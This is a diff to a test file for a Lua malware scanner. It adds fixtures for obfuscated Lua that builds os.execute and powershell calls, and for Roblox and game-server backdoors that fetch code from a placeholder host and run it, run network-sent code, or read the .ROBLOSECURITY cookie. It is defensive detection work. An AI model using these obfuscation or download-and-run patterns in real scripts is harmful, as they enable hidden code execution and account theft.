@@ -14,7 +14,7 @@ import zipfile
 import zlib
 from unittest import mock
 
-from lua_decode_check import bytecode, carriers, cli, files, luatext, pe, prometheus, python, report, scan, scramble, unpack
+from lua_decode_check import bytecode, carriers, cli, files, fold, luatext, pe, prometheus, python, report, scan, scramble, unpack
 from tests import samples
 
 TEXTS = ["string", "print", "table.insert", "https://example.com/a", "os.execute", "x"]
@@ -23,6 +23,7 @@ TEXTS = ["string", "print", "table.insert", "https://example.com/a", "os.execute
 class LuaText(unittest.TestCase):
     def test_unescape(self):
         self.assertEqual(luatext.unescape(rb"\104\x69\z   !\n\\"), b"hi!\n\\")
+        self.assertEqual(luatext.unescape(rb"\u{68}\u{0069}\u{20AC}\u{FFFFFFFF}u{1}"), "hi\u20ac?u{1}".encode())
 
     def test_literals(self):
         values = [v for _, _, v in luatext.literals(rb"""a="x\"y" b='z' c=[==[q]]q]==]""")]
@@ -254,13 +255,120 @@ class Scan(unittest.TestCase):
         self.assertTrue(scan.scan(samples.luraph13()).blind)
         self.assertFalse(scan.scan(samples.luraph14()).mostly)
 
+    def test_endless_quotes_cannot_keep_it_busy(self):
+        for source in (b"[" * 60_000, b"[=[" * 40_000, b"--[[" * 40_000, b'"' + b'\\"' * 60_000, b"'" + b"\\'" * 60_000,
+                       b'os.execute("x") ' + b"cdef[[" * 20_000, b'os.execute("x") ' + b'cdef"\\"' * 20_000):
+            started = time.perf_counter()
+            scan.scan(source)
+            self.assertLess(time.perf_counter() - started, 8, source[:30])
+
+    def test_comments_without_an_end(self):
+        self.assertEqual(luatext.split_comments(b"a [[ b --[[ c\nd")[0], b"a [[ b  \nd")
+        self.assertEqual(luatext.split_comments(b"--[=[ a ]] ]=] b [==[ --x ]==] --y")[0], b"  b [==[ --x ]==]  ")
+
     def test_patterns_stay_fast_on_packed_data(self):
         text = "".join(random.Random(3).choices("0123456789ABCDEF", k=300_000))
         started = time.perf_counter()
-        for _, _, pattern in scan.RULES:
+        for _, _, pattern in scan.RULES + scan.LUA_RULES:
             pattern.findall(text)
         scan.URL.findall(text)
         self.assertLess(time.perf_counter() - started, 5)
+
+
+class Folding(unittest.TestCase):
+    """Text and names that a script puts together itself."""
+
+    KNOWN = (
+        ('_G["o".."s"]["exe".."cute"]("x")', "os.execute("), ('local o = os; o.execute("x")', "os.execute("),
+        ('pcall(getfenv()["os"]["execute"], "x")', "os.execute"), ('rawget(_G, "io")["popen"]("x")', "io.popen("),
+        ('local a, b = "pow", "ershell" f(a..b)', "powershell"), ("f([[pow]]..'er'..\"shell\")", "powershell"),
+        ('f(("llehsrewop"):reverse())', "powershell"), ('f(string.reverse"llehsrewop")', "powershell"),
+        ('f(("pXoXwXeXrshell"):gsub("X", ""))', "powershell"), ('f(("p1o22wer"):gsub("%d+", "")..("SHELL"):lower())', "powershell"),
+        ('local t = {"po", "wer", [4] = "x", s = "shell"} f(table.concat({t[1], t[2], t.s}))', "powershell"),
+        ('local M = {} M.a = "power" M["b"] = "shell" f(M.a..M.b)', "powershell"),
+        ('local c = string.char f(c(0x70, 110+1, 7*17, 101, 228/2, 114~1, 104, 101, 108, 108))', "powershell"),
+        ('f(string.char(table.unpack({112, 111, 119, 101, 114})).."shell")', "powershell"),
+        ('f(("706f776572"):gsub("..", function(h) return string.char(tonumber(h, 16)) end).."shell")', "powershell"),
+        ('f(("%s%s%03d"):format("power", "shell", 7))', "powershell007"), ('f(("xpowersx"):sub(2, -2).."hell")', "powershell"),
+        ('local s = "a" s = s.."b" s = s.."c" f(s.."d")', "abcd"), ('f(#"abc"..2^3 ..-5)', "38-5"),
+        ('local s = game:HttpGet("x") loadstring(s)()', "loadstring(game:HttpGet("),
+        ('local H = game:GetService("HttpService") load(H:GetAsync(u))()', "load(HttpService:GetAsync("),
+        ('local r = syn.request({Url = "x"}).Body loadstring(r)()', "loadstring(syn.request("),
+    )
+
+    def test_known_answers(self):
+        for source, expected in self.KNOWN:
+            found, whole = fold.fold(source.encode())
+            self.assertIn(expected, found, source)
+            self.assertTrue(whole)
+
+    def test_unknown_values_are_left_alone(self):
+        for source in ('local x = "ab" function f(x) print(x.."cd") end', 'local x = "ab" for x in p() do f(x.."cd") end',
+                       'local x = "ab" x = g() f(x.."cd")', 'local x = "ab" do local x = g() f(x.."cd") end', 'f(g("x").."abcd")',
+                       'local t = {x = "ab"} t.x = g() f(t.x.."cd")', "print(1 + 2, x.y)", 'f(("a"):rep(1e9))', "f(1/0 .. 'abc')"):
+            self.assertEqual([t for t in fold.fold(source.encode())[0] if "cd" in t and t != "cd"], [], source)
+        self.assertIn("abcd", fold.fold(b'local x = "ab" do local x = g() end f(x.."cd")')[0])
+
+    def test_the_rules_see_it(self):
+        for source in (b'_G["o".."s"]["exe".."cute"]("x")', b'local t={"power","shell"} f(t[1]..t[2])',
+                       b'ffi.cdef[[int x(int);]] local o = _G["os"] o["execute"]("x")'):
+            self.assertIn((scan.HIGH, "starts programs"), scan.scan(source).hits, source)
+
+    def test_scripts_inside_scripts(self):
+        inner = b'local a = 1 local b = 2 local f = function() return _G["o".."s"]["execute"]("x") end f()'
+        for _ in range(4):
+            inner = b'local a = 1 local b = function() return 1 end load(decode("' + base64.b64encode(inner) + b'"))()'
+        found = scan.scan(inner)
+        self.assertIn((scan.HIGH, "starts programs"), found.hits)
+        self.assertEqual(found.blind, [])
+        for _ in range(4):
+            inner = b'local a = 1 local b = function() return 1 end load(decode("' + base64.b64encode(inner) + b'"))()'
+        self.assertTrue(scan.scan(inner).blind)
+        packed = base64.b64encode(samples.moonsec(TEXTS * 5))
+        found = scan.scan(b'local a = 1 local b = 2 local c = 3 load(decode("' + packed + b'"))()')
+        self.assertIn("MoonSec V3", [r.protector for r in found.protectors])
+
+    def test_backdoors(self):
+        rules = {
+            "runs downloaded text as code": (
+                b'http.Fetch("https://a.example/x", function(body, size) RunString(body) end)',
+                b'PerformHttpRequest("https://a.example/" .. n(1),\n function(e, d, h)\n local s = 1\n assert(load(d))() end)',
+                b'loadstring(game:HttpGetAsync(u))()', b'local s = game["HttpGet"](game, u) loadstring(s)()'),
+            "runs text that others send as code": (
+                b'net.Receive("a", function(len, ply) RunString(net.ReadString()) end)',
+                b'RegisterNetEvent("a") AddEventHandler("a", function(code) load(code)() end)'),
+            "reads the Roblox login": (b'f(".ROBLO" .. "SECURITY")',),
+            "loads a Roblox module by its number, which its owner can change at any time": (b"require(1234567890)()",),
+        }
+        for rule, scripts in rules.items():
+            for source in scripts:
+                self.assertIn(rule, {name for _, name in scan.scan(source).hits}, source)
+        for source in (b'http.Fetch(u, function(body) print(body) end) RunString(x)', b'AddEventHandler("a", function(id) load(other) end)',
+                       b'http.Fetch(u, function(b) end) function g(c) load(c) end', b'cfg.load(function(a) x(a) end)'):
+            self.assertNotIn(scan.HIGH, {level for level, _ in scan.scan(source).hits}, source)
+
+    def test_damage_and_tricks_never_crash(self):
+        rand = random.Random(4)
+        whole = " ".join(source for source, _ in self.KNOWN)
+        parts = whole.replace("(", " ( ").replace("{", " { ").replace("[", " [ ").split(" ")
+        for _ in range(400):
+            fold.fold(" ".join(rand.sample(parts, 60)).encode())
+        for _ in range(100):
+            data = bytearray(whole.encode())
+            for _ in range(10):
+                data[rand.randrange(len(data))] = rand.randrange(256)
+            fold.fold(bytes(data))
+
+    def test_stays_fast(self):
+        tricks = (b"(" * 60_000 + b'"a".."bcd"', b"{" * 60_000, b"f(" * 30_000, b'x="ab" ' + b"x=x..x " * 400, b"[" * 60_000,
+                  b'f(("a"):rep(200000):gsub(".-.-.-b", ""))', b'x=("a"):rep(150000) ' + b'f(x.."b") ' * 5000,
+                  b'"a"..' * 60_000, b"local t={" + b"{1}," * 60_000 + b"}", b"t={function() " * 20_000,
+                  b'http.get(f, function(a,' * 5000, b"string.char(" * 30_000, b"-" * 60_000 + b"1", b"f'" * 60_000, b'"' + b'\\"' * 60_000)
+        for source in tricks:
+            started = time.perf_counter()
+            fold.fold(source)
+            scan._find(scan.LUA_RULES, source.decode())
+            self.assertLess(time.perf_counter() - started, 8, source[:30])
 
 
 class Report(unittest.TestCase):
@@ -405,15 +513,43 @@ class CompiledLua(unittest.TestCase):
         self.check(samples.luajit(self.CODE), "LuaJIT 2.1")
         self.check(samples.luajit(self.CODE, stripped=True), "LuaJIT 2.1", names=False)
 
+    def test_oldest_and_newest_lua(self):
+        for order in "<>":
+            self.check(samples.lua55(self.CODE, order), "Lua 5.5")
+            for size_t in (4, 8):
+                self.check(samples.lua50(self.CODE, order, size_t), "Lua 5.0")
+
+    def test_luau(self):
+        for version in (3, 4, 5, 6, 7, 9, 11, 12, 14, 100):
+            for types in (1, 2, 3):
+                with self.subTest(version=version, types=types):
+                    data = samples.luau(self.CODE, version, types)
+                    self.assertEqual(files.kind(data), "LUAU BYTECODE")
+                    found, functions = bytecode.read(data)
+                    self.assertEqual(found, "Luau")
+                    for (constants, variables), texts in zip(self.CODE, reversed(functions)):
+                        self.assertEqual(texts[:len(constants)], constants)
+                        self.assertLessEqual({*variables, "up"}, set(texts))
+                    self.assertIn("Vector3" if version > 3 and types == 3 else "up", functions[-1])
+                    self.assertIn((scan.HIGH, "starts programs"), scan.scan(data).hits)
+        data = samples.luau(self.CODE)
+        for other in (data[:-1], data + b"\0", data[:40], b"\t\1 text", b"\n\1\1\1", b"\3" * 40, b"\n\nlocal x = 1 -- text"):
+            self.assertNotEqual(files.kind(other), "LUAU BYTECODE")
+
+    def test_download_and_run_in_compiled_code(self):
+        data = samples.luau([(["game", "HttpGet", "https://a.example/x", "loadstring"], [])])
+        self.assertIn((scan.HIGH, "runs downloaded text as code"), scan.scan(data).hits)
+
     def test_rules_see_calls(self):
-        for data in (samples.luajit(self.CODE), samples.lua(0x51, self.CODE)):
+        for data in (samples.luajit(self.CODE), samples.lua(0x51, self.CODE), samples.lua50(self.CODE), samples.lua55(self.CODE)):
             found = scan.scan(data)
             self.assertIn((scan.HIGH, "starts programs"), found.hits)
             self.assertEqual(found.blind, [])
         self.assertNotIn((scan.HIGH, "starts programs"), scan.scan(samples.luajit([(["os", "x"], []), (["execute", "x"], [])])).hits)
 
     def test_damaged_files_are_not_called_checked(self):
-        for whole in (samples.luajit(self.CODE), *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
+        for whole in (samples.luajit(self.CODE), samples.lua50(self.CODE), samples.lua55(self.CODE),
+                      *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
             for data in (whole[:len(whole) // 2], whole[:-3], whole[:5]):
                 with self.assertRaises(bytecode.Damaged):
                     bytecode.read(data)
@@ -424,7 +560,8 @@ class CompiledLua(unittest.TestCase):
 
     def test_random_damage_never_crashes(self):
         rand = random.Random(5)
-        for whole in (samples.luajit(self.CODE), *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
+        for whole in (samples.luajit(self.CODE), samples.lua50(self.CODE), samples.lua55(self.CODE), samples.luau(self.CODE),
+                      samples.luau(self.CODE, 12), *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
             for _ in range(300):
                 data = bytearray(whole)
                 for _ in range(rand.randrange(1, 4)):
